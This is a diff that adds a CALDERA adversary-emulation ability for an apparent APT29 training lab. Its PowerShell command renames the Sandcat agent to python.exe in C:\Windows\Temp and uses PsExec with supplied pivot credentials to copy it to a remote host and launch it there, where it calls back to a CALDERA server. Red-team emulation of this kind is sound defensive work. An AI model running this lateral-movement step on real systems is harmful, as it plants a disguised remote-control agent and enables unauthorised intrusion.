@@ -1,0 +1,60 @@
+- tactic: lateral-movement
+  technique_name: Ingress Tool Transfer
+  technique_id: T1105
+  name: Copy Sandcat File Lab
+  description: Copy Sandcat file using PsExec
+  executors:
+  - name: psh
+    platform: windows
+    command: '$ErrorActionPreference = ''Stop'';
+
+      $payload = ''.\sandcat.go-windows'';
+
+      $destination = ''C:\Windows\Temp\python.exe'';
+
+      $psexec = ''C:\Program Files\SysInternalsSuite\PsExec64.exe'';
+
+      $server = ''#{server}''.Replace(''\:'', '':'');
+
+      $target = (''\'' * 2) + ''#{pivot_machine_hostname}'';
+
+      if (-not (Test-Path -LiteralPath $payload -PathType Leaf)) { throw "Missing
+      payload: $payload" };
+
+      if (-not (Test-Path -LiteralPath $psexec -PathType Leaf)) { throw "Missing PsExec:
+      $psexec" };
+
+      if ($server -notmatch ''^https?://'') { throw "Invalid CALDERA server: $server"
+      };
+
+      Move-Item -LiteralPath $payload -Destination $destination -Force;
+
+      & $psexec -accepteula $target -u ''#{pivot.auth.username}'' -p ''#{pivot.auth.password}''
+      -i #{user.session.id} -w ''C:\Users\Public\APT29Lab'' -d -f -c $destination
+      -group ''day-1-lateral-movement'' -server $server;
+
+      $result = $LASTEXITCODE;
+
+      Write-Output "PsExec returned $result; verify the new NASHUA agent in CALDERA";'
+    code: null
+    language: null
+    build_target: null
+    payloads:
+    - sandcat.go-windows
+    uploads: []
+    timeout: 120
+    parsers: []
+    cleanup: []
+    variations: []
+    additional_info: {}
+  requirements: []
+  privilege: ''
+  repeatable: false
+  buckets:
+  - lateral-movement
+  additional_info: {}
+  access: {}
+  singleton: false
+  plugin: ''
+  delete_payload: true
+  id: 25c04fee-301f-48b2-a7dc-0a77eda66091
